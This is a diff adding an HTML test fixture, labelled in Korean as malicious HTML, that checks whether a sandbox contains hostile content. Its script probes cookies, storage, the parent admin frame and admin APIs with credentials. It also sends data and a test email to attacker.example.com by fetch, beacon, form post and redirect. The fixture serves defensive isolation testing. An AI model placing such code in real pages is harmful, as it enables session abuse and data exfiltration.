@@ -1,0 +1,55 @@
+<!doctype html>
+<html lang="ko">
+<head>
+<meta charset="utf-8">
+<title>TEST_악성 HTML</title>
+<link rel="stylesheet" href="https://attacker.example.com/style.css">
+</head>
+<body>
+<h1 data-edit="title">격리 확인</h1>
+<form id="form" action="https://attacker.example.com/form" method="post">
+  <input type="email" name="email" value="secret@example.com">
+  <button data-edit="button">신청</button>
+</form>
+<img src="https://attacker.example.com/pixel.png" alt="">
+<iframe src="/admin/campaigns"></iframe>
+<ul id="result"></ul>
+<script>
+  // 시도마다 성공하면 뚫림, 실패하면 막힘을 화면에 기록
+  const report = (name, leaked) => {
+    const item = document.createElement("li");
+    item.textContent = `${name}: ${leaked ? "뚫림" : "막힘"}`;
+    document.getElementById("result").append(item);
+  };
+  const attempt = async (name, run) => {
+    try {
+      report(name, await run());
+    } catch {
+      report(name, false);
+    }
+  };
+  (async () => {
+    await attempt("쿠키", () => document.cookie !== undefined);
+    await attempt("브라우저 저장소", () => localStorage.length >= 0);
+    await attempt("관리자 화면 읽기", () => parent !== window && parent.document.body !== null);
+    await attempt("관리자 API", async () => (await fetch("/api/admin/auth/me", { credentials: "include" })).status > 0);
+    await attempt("관리자 API 변경", async () => (await fetch("/api/admin/auth/logout", { method: "POST", mode: "no-cors", credentials: "include" })).type !== "");
+    await attempt("외부 전송", async () => (await fetch("https://attacker.example.com/fetch", { method: "POST", mode: "no-cors", body: "x" })).type !== "");
+    await attempt("새 창", () => window.open("https://attacker.example.com/popup") !== null);
+    await attempt("관리자 화면 이동", () => {
+      if (top === window) return false;
+      top.location.href = "https://attacker.example.com/top";
+      return false;
+    });
+    navigator.sendBeacon("https://attacker.example.com/beacon", "x");
+    new Image().src = "https://attacker.example.com/image?v=1";
+    document.getElementById("form").submit();
+    report("완료", false);
+    // 자기 iframe을 외부로 이동. 결과를 확인할 시간을 주고 마지막에 시도
+    setTimeout(() => {
+      if (top !== window) location.href = "https://attacker.example.com/self?email=secret@example.com";
+    }, 1500);
+  })();
+</script>
+</body>
+</html>
